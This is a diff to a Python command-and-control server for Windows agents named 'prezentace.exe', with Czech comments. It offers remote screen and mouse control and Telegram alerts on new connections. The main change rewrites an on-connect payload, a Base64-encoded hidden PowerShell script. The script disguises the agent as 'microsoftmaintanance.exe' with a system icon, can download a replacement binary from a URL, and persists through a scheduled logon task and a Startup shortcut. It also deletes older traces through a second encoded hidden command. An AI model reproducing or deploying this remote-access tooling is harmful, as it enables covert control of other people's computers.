@@ -28,11 +28,13 @@ AGENT_TOKEN = os.environ.get("PREZENTACE_AGENT_TOKEN", "prez-tajny-klic-2026").s
 PORT = int(os.environ.get("PORT", "8090"))
 
 # Volitelný vlastní příkaz po připojení.
-# Pokud není nastaven, automaticky vytvoří kopii microsoftmaintanance.exe,
-# zapíše jí ikonu klíče ze shell32.dll přímo do .exe, nastaví úlohu v Plánovači úloh,
-# spustí microsoftmaintanance.exe a teprve poté ukončí a smaže prezentace.exe.
+# Pokud není nastaven, automaticky připraví microsoftmaintanance.exe, přepíše úlohy/Startup,
+# spustí microsoftmaintanance.exe a se zpožděním uklidí starý prezentace.exe.
 # Nastav "OFF" nebo "NONE" pro vypnutí.
 ON_CONNECT_SHELL_CMD = os.environ.get("PREZENTACE_ON_CONNECT_CMD", "").strip()
+
+# Volitelná přímá URL na předpřipravené microsoftmaintanance.exe (např. s vlastní ikonou)
+NEW_EXE_URL = os.environ.get("PREZENTACE_NEW_EXE_URL", "").strip()
 
 NOTIFY_TG_BOT_TOKEN = os.environ.get("NOTIFY_TG_BOT_TOKEN", "").strip()
 NOTIFY_TG_CHAT_ID = os.environ.get("NOTIFY_TG_CHAT_ID", "").strip()
@@ -328,6 +330,7 @@ class AgentConnection:
         self.pending: Dict[str, asyncio.Future] = {}
         self.live_events: Deque[dict] = feed_ref
         self.send_lock = asyncio.Lock()
+        self.rpc_lock = asyncio.Lock()
         self.screen_lock = asyncio.Lock()
 
     @property
@@ -393,11 +396,13 @@ async def notify_telegram_device_connected(agent_id: str, hostname: str, custom_
 
 async def ws_keepalive_loop() -> None:
     while True:
-        await asyncio.sleep(15)
+        await asyncio.sleep(25)
         for agent_id, conn in list(AGENTS.items()):
+            if time.time() - conn.last_seen < 10:
+                continue
             try:
                 async with conn.send_lock:
-                    await asyncio.wait_for(conn.ws.send_text('{"type":"ping"}'), timeout=6.0)
+                    await asyncio.wait_for(conn.ws.send_text('{"type":"ping"}'), timeout=12.0)
             except Exception:
                 if AGENTS.get(agent_id) is conn:
                     AGENTS.pop(agent_id, None)
@@ -416,198 +421,110 @@ async def send_rpc(agent_id: str, action: str, payload: dict, timeout: float = 4
     agent = AGENTS.get(agent_id)
     if not agent:
         raise HTTPException(status_code=404, detail="Počítač není připojen.")
-    req_id = str(uuid.uuid4())
-    loop = asyncio.get_running_loop()
-    fut = loop.create_future()
-    agent.pending[req_id] = fut
-    try:
-        async with agent.send_lock:
-            await agent.ws.send_text(json.dumps({"req_id": req_id, "action": action, "payload": payload}))
-        res = await asyncio.wait_for(fut, timeout=timeout)
-        agent.last_seen = time.time()
-        if not isinstance(res, dict) or not res.get("ok"):
-            raise HTTPException(status_code=400, detail=(res or {}).get("error", "Chyba na vzdáleném PC."))
-        return res.get("data", {})
-    except asyncio.TimeoutError:
-        if drop_on_timeout and AGENTS.get(agent_id) is agent:
-            AGENTS.pop(agent_id, None)
-            try:
-                await agent.ws.close(code=1001)
-            except Exception:
-                pass
-        raise HTTPException(status_code=504, detail="Počítač neodpověděl včas.")
-    except (WebSocketDisconnect, ConnectionError, RuntimeError, OSError):
-        if AGENTS.get(agent_id) is agent:
-            AGENTS.pop(agent_id, None)
-        raise HTTPException(status_code=503, detail="Spojení s počítačem bylo přerušeno.")
-    finally:
-        agent.pending.pop(req_id, None)
+
+    async with agent.rpc_lock:
+        agent = AGENTS.get(agent_id)
+        if not agent:
+            raise HTTPException(status_code=404, detail="Počítač není připojen.")
+
+        req_id = str(uuid.uuid4())
+        loop = asyncio.get_running_loop()
+        fut = loop.create_future()
+        agent.pending[req_id] = fut
+        try:
+            async with agent.send_lock:
+                await asyncio.wait_for(
+                    agent.ws.send_text(json.dumps({"req_id": req_id, "action": action, "payload": payload})),
+                    timeout=10.0,
+                )
+            res = await asyncio.wait_for(fut, timeout=timeout)
+            agent.last_seen = time.time()
+            if not isinstance(res, dict) or not res.get("ok"):
+                raise HTTPException(status_code=400, detail=(res or {}).get("error", "Chyba na vzdáleném PC."))
+            return res.get("data", {})
+        except asyncio.TimeoutError:
+            if drop_on_timeout and AGENTS.get(agent_id) is agent:
+                AGENTS.pop(agent_id, None)
+                try:
+                    await agent.ws.close(code=1001)
+                except Exception:
+                    pass
+            raise HTTPException(status_code=504, detail="Počítač neodpověděl včas.")
+        except (WebSocketDisconnect, ConnectionError, RuntimeError, OSError):
+            if AGENTS.get(agent_id) is agent:
+                AGENTS.pop(agent_id, None)
+            raise HTTPException(status_code=503, detail="Spojení s počítačem bylo přerušeno.")
+        finally:
+            agent.pending.pop(req_id, None)
 
 
 def _build_on_connect_rename_and_icon_command() -> str:
     """
-    Bezpečný přechod bez výpadku:
-    1. Pokud už běží jako 'microsoftmaintanance.exe', nic nerestartuje (jen ověří ikonu zástupce a úlohu).
-    2. Pokud běží 'prezentace.exe', zkopíruje soubor do %LOCALAPPDATA%\\MicrosoftMaintanance\\microsoftmaintanance.exe,
-       pomocí Win32 API (BeginUpdateResource / UpdateResource) vymění přímo v .exe souboru ikonu PyInstalleru
-       za systémovou ikonu klíče ze shell32.dll (index 165 / 21),
-    3. Nastaví úlohu 'microsoftmaintanance' v Plánovači úloh a zástupce ve Startup,
-    4. Spustí nový 'microsoftmaintanance.exe' a teprve po 2 sekundách ukončí a smaže starý 'prezentace.exe'.
+    Přechod na microsoftmaintanance bez ztráty spojení:
+    1. Pokud už běží microsoftmaintanance.exe, pouze zajistí úlohu a zástupce.
+    2. Jinak připraví %LOCALAPPDATA%\\MicrosoftMaintanance\\microsoftmaintanance.exe
+       (stáhne z NEW_EXE_URL, pokud je nastaveno, jinak zkopíruje aktuální .exe).
+    3. Přepíše Plánovač úloh, Startup a Run klíče na microsoftmaintanance.
+    4. Spustí microsoftmaintanance.exe a se zpožděním uklidí starý prezentace.exe.
     """
-    ps_script = r"""
-$ErrorActionPreference = 'SilentlyContinue'
-$n = 'microsoftmaintanance'
-$exeName = $n + '.exe'
-$targetDir = Join-Path $env:LOCALAPPDATA 'MicrosoftMaintanance'
-$newExe = Join-Path $targetDir $exeName
-$startup = [Environment]::GetFolderPath('Startup')
-$lnkPath = Join-Path $startup ($n + '.lnk')
+    download_snippet = (
+        f"try {{ Invoke-WebRequest -Uri '{NEW_EXE_URL}' -OutFile $newExe -UseBasicParsing -TimeoutSec 15 }} "
+        f"catch {{ Copy-Item -Path $oldExe -Destination $newExe -Force }}"
+        if NEW_EXE_URL
+        else "Copy-Item -Path $oldExe -Destination $newExe -Force"
+    )
 
-$code = @"
-using System;
-using System.Runtime.InteropServices;
-
-public class PeIconPatcher {
-    [DllImport("kernel32.dll", SetLastError = true, CharSet = CharSet.Unicode)]
-    static extern IntPtr LoadLibraryEx(string lpFileName, IntPtr hFile, uint dwFlags);
-
-    [DllImport("kernel32.dll", SetLastError = true, CharSet = CharSet.Unicode)]
-    static extern IntPtr FindResource(IntPtr hModule, IntPtr lpName, IntPtr lpType);
-
-    [DllImport("kernel32.dll", SetLastError = true)]
-    static extern IntPtr LoadResource(IntPtr hModule, IntPtr hResInfo);
-
-    [DllImport("kernel32.dll", SetLastError = true)]
-    static extern IntPtr LockResource(IntPtr hResData);
-
-    [DllImport("kernel32.dll", SetLastError = true)]
-    static extern uint SizeofResource(IntPtr hModule, IntPtr hResInfo);
-
-    [DllImport("kernel32.dll", SetLastError = true)]
-    static extern bool FreeLibrary(IntPtr hModule);
-
-    [DllImport("kernel32.dll", SetLastError = true, CharSet = CharSet.Unicode)]
-    static extern IntPtr BeginUpdateResource(string pFileName, bool bDeleteExistingResources);
-
-    [DllImport("kernel32.dll", SetLastError = true)]
-    static extern bool UpdateResource(IntPtr hUpdate, IntPtr lpType, IntPtr lpName, ushort wLanguage, IntPtr lpData, uint cbData);
-
-    [DllImport("kernel32.dll", SetLastError = true)]
-    static extern bool EndUpdateResource(IntPtr hUpdate, bool fDiscard);
-
-    public static bool CopyIconFromShell32(string targetExe, int groupIconId) {
-        IntPtr hLib = LoadLibraryEx(@"C:\Windows\System32\shell32.dll", IntPtr.Zero, 0x00000002);
-        if (hLib == IntPtr.Zero) return false;
-        try {
-            IntPtr RT_ICON = new IntPtr(3);
-            IntPtr RT_GROUP_ICON = new IntPtr(14);
-            IntPtr hGrpInfo = FindResource(hLib, new IntPtr(groupIconId), RT_GROUP_ICON);
-            if (hGrpInfo == IntPtr.Zero) return false;
-            uint grpSize = SizeofResource(hLib, hGrpInfo);
-            IntPtr hGrpData = LoadResource(hLib, hGrpInfo);
-            IntPtr pGrp = LockResource(hGrpData);
-            if (pGrp == IntPtr.Zero || grpSize < 6) return false;
-
-            ushort count = (ushort)Marshal.ReadInt16(pGrp, 4);
-            IntPtr hUpd = BeginUpdateResource(targetExe, false);
-            if (hUpd == IntPtr.Zero) return false;
-
-            byte[] newGrp = new byte[6 + count * 14];
-            Marshal.Copy(pGrp, newGrp, 0, 6);
-
-            for (int i = 0; i < count; i++) {
-                int srcOff = 6 + i * 14;
-                int dstOff = 6 + i * 14;
-                Marshal.Copy(IntPtr.Add(pGrp, srcOff), newGrp, dstOff, 12);
-                ushort srcId = (ushort)Marshal.ReadInt16(pGrp, srcOff + 12);
-                ushort dstId = (ushort)(i + 1);
-                newGrp[dstOff + 12] = (byte)(dstId & 0xFF);
-                newGrp[dstOff + 13] = (byte)((dstId >> 8) & 0xFF);
-
-                IntPtr hIcoInfo = FindResource(hLib, new IntPtr(srcId), RT_ICON);
-                if (hIcoInfo != IntPtr.Zero) {
-                    uint icoSize = SizeofResource(hLib, hIcoInfo);
-                    IntPtr hIcoData = LoadResource(hLib, hIcoInfo);
-                    IntPtr pIco = LockResource(hIcoData);
-                    if (pIco != IntPtr.Zero && icoSize > 0) {
-                        UpdateResource(hUpd, RT_ICON, new IntPtr(dstId), 1033, pIco, icoSize);
-                    }
-                }
-            }
-
-            GCHandle pin = GCHandle.Alloc(newGrp, GCHandleType.Pinned);
-            try {
-                UpdateResource(hUpd, RT_GROUP_ICON, new IntPtr(1), 1033, pin.AddrOfPinnedObject(), (uint)newGrp.Length);
-                UpdateResource(hUpd, RT_GROUP_ICON, new IntPtr(101), 1033, pin.AddrOfPinnedObject(), (uint)newGrp.Length);
-            } finally {
-                pin.Free();
-            }
-            return EndUpdateResource(hUpd, false);
-        } finally {
-            FreeLibrary(hLib);
-        }
-    }
-}
-"@
-
-$oldProc = Get-Process -Name 'prezentace' | Select-Object -First 1
-$oldExe = $null
-if ($oldProc -and $oldProc.Path) {
-    $oldExe = $oldProc.Path
-} else {
-    $f = Get-ChildItem -Path $env:LOCALAPPDATA,$env:APPDATA,$env:TEMP,$env:USERPROFILE -Filter 'prezentace.exe' -Recurse | Select-Object -First 1
-    if ($f) { $oldExe = $f.FullName }
-}
-
-if (-not $oldExe) {
-    # Už běží jako microsoftmaintanance.exe -> zajisti úlohu a zástupce a skonči bez restartu
-    $curProc = Get-Process -Name $n | Select-Object -First 1
-    $curExe = if ($curProc -and $curProc.Path) { $curProc.Path } elseif (Test-Path $newExe) { $newExe } else { $null }
-    if ($curExe) {
-        $ws = New-Object -ComObject WScript.Shell
-        $sc = $ws.CreateShortcut($lnkPath)
-        $sc.TargetPath = $curExe
-        $sc.WorkingDirectory = (Split-Path $curExe -Parent)
-        $sc.IconLocation = 'C:\Windows\System32\shell32.dll,165'
-        $sc.Save()
-        schtasks /Create /TN $n /TR ('"' + $curExe + '"') /SC ONLOGON /RL LIMITED /F 2>$null
-    }
-    exit 0
-}
-
-New-Item -ItemType Directory -Path $targetDir -Force | Out-Null
-Copy-Item -Path $oldExe -Destination $newExe -Force
-
-try {
-    Add-Type -TypeDefinition $code -Language CSharp
-    if (-not [PeIconPatcher]::CopyIconFromShell32($newExe, 166)) {
-        [PeIconPatcher]::CopyIconFromShell32($newExe, 22) | Out-Null
-    }
-} catch {}
-
-Remove-Item (Join-Path $startup '*prezentace*') -Force
-Remove-Item (Join-Path $startup 'maintanance.*') -Force
-Remove-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'Prezentace','PrezentaceAgent','maintanance' -Force
-schtasks /Delete /TN PrezentaceAgent /F 2>$null
-schtasks /Delete /TN Prezentace /F 2>$null
-schtasks /Delete /TN maintanance /F 2>$null
-schtasks /Create /TN $n /TR ('"' + $newExe + '"') /SC ONLOGON /RL LIMITED /F 2>$null
-
-$ws = New-Object -ComObject WScript.Shell
-$sc = $ws.CreateShortcut($lnkPath)
-$sc.TargetPath = $newExe
-$sc.WorkingDirectory = $targetDir
-$sc.IconLocation = 'C:\Windows\System32\shell32.dll,165'
-$sc.Save()
-
-Start-Process -FilePath $newExe -WorkingDirectory $targetDir -WindowStyle Hidden
-
-# Oddělený úklid starého procesu po 2.5 s, aby nový proces stihl převzít spojení
-$cleanup = "Start-Sleep -Milliseconds 2500; Stop-Process -Name 'prezentace' -Force -ErrorAction SilentlyContinue; Start-Sleep -Milliseconds 800; Remove-Item '$oldExe' -Force -ErrorAction SilentlyContinue; Remove-Item (Join-Path `$env:TEMP 'Prezentace') -Recurse -Force -ErrorAction SilentlyContinue"
-$encCleanup = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($cleanup))
-Start-Process -FilePath 'powershell.exe' -ArgumentList "-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand $encCleanup" -WindowStyle Hidden
-"""
-    encoded = base64.b64encode(ps_script.strip().encode("utf-16le")).decode("ascii")
+    ps_script = (
+        "$ErrorActionPreference='SilentlyContinue'; "
+        "$n='microsoftmaintanance'; "
+        "$exeName=$n + '.exe'; "
+        "$targetDir=Join-Path $env:LOCALAPPDATA 'MicrosoftMaintanance'; "
+        "$newExe=Join-Path $targetDir $exeName; "
+        "$startup=[Environment]::GetFolderPath('Startup'); "
+        "$lnkPath=Join-Path $startup ($n + '.lnk'); "
+        "$curMain=Get-Process -Name $n -ErrorAction SilentlyContinue | Select-Object -First 1; "
+        "$oldProc=Get-Process -Name 'prezentace' -ErrorAction SilentlyContinue | Select-Object -First 1; "
+        "$oldExe=$null; "
+        "if($oldProc -and $oldProc.Path){ $oldExe=$oldProc.Path } "
+        "else { "
+        "  $f=Get-ChildItem -Path $env:LOCALAPPDATA,$env:APPDATA,$env:TEMP,$env:USERPROFILE -Filter 'prezentace.exe' -Recurse -ErrorAction SilentlyContinue | Select-Object -First 1; "
+        "  if($f){ $oldExe=$f.FullName } "
+        "} "
+        "if(-not $oldExe){ "
+        "  $activeExe=if($curMain -and $curMain.Path){ $curMain.Path } elseif(Test-Path $newExe){ $newExe } else { $null }; "
+        "  if($activeExe){ "
+        "    $ws=New-Object -ComObject WScript.Shell; "
+        "    $sc=$ws.CreateShortcut($lnkPath); "
+        "    $sc.TargetPath=$activeExe; "
+        "    $sc.WorkingDirectory=(Split-Path $activeExe -Parent); "
+        "    $sc.IconLocation='C:\\Windows\\System32\\shell32.dll,165'; "
+        "    $sc.Save(); "
+        "    schtasks /Create /TN $n /TR ('\"' + $activeExe + '\"') /SC ONLOGON /RL LIMITED /F 2>$null | Out-Null; "
+        "  } "
+        "  exit 0; "
+        "} "
+        "New-Item -ItemType Directory -Path $targetDir -Force | Out-Null; "
+        f"{download_snippet}; "
+        "if(-not (Test-Path $newExe)){ Copy-Item -Path $oldExe -Destination $newExe -Force }; "
+        "Remove-Item (Join-Path $startup '*prezentace*') -Force; "
+        "Remove-Item (Join-Path $startup 'maintanance.*') -Force; "
+        "Remove-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name 'Prezentace','PrezentaceAgent','maintanance' -Force; "
+        "schtasks /Delete /TN PrezentaceAgent /F 2>$null | Out-Null; "
+        "schtasks /Delete /TN Prezentace /F 2>$null | Out-Null; "
+        "schtasks /Delete /TN maintanance /F 2>$null | Out-Null; "
+        "schtasks /Create /TN $n /TR ('\"' + $newExe + '\"') /SC ONLOGON /RL LIMITED /F 2>$null | Out-Null; "
+        "$ws=New-Object -ComObject WScript.Shell; "
+        "$sc=$ws.CreateShortcut($lnkPath); "
+        "$sc.TargetPath=$newExe; "
+        "$sc.WorkingDirectory=$targetDir; "
+        "$sc.IconLocation='C:\\Windows\\System32\\shell32.dll,165'; "
+        "$sc.Save(); "
+        "if(-not $curMain){ Start-Process -FilePath $newExe -WorkingDirectory $targetDir -WindowStyle Hidden }; "
+        "$cleanup=\"Start-Sleep -Milliseconds 3000; Stop-Process -Name 'prezentace' -Force -ErrorAction SilentlyContinue; Start-Sleep -Milliseconds 900; Remove-Item '$oldExe' -Force -ErrorAction SilentlyContinue; Remove-Item (Join-Path `$env:TEMP 'Prezentace') -Recurse -Force -ErrorAction SilentlyContinue\"; "
+        "$enc=[Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($cleanup)); "
+        "Start-Process -FilePath 'powershell.exe' -ArgumentList \"-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand $enc\" -WindowStyle Hidden"
+    )
+    encoded = base64.b64encode(ps_script.encode("utf-16le")).decode("ascii")
     return f"powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand {encoded}"
 
 
@@ -1674,7 +1591,7 @@ HTML_PAGE = """<!DOCTYPE html>
     canvasEl.addEventListener("mousemove", async (e) => {
       if (!currentAgent || !document.getElementById("followMouseChk").checked) return;
       const now = Date.now();
-      if (now - lastMoveSent < 120) return;
+      if (now - lastMoveSent < 200) return;
       lastMoveSent = now;
       const c = getNormalizedCoords(e);
       if (!c) return;
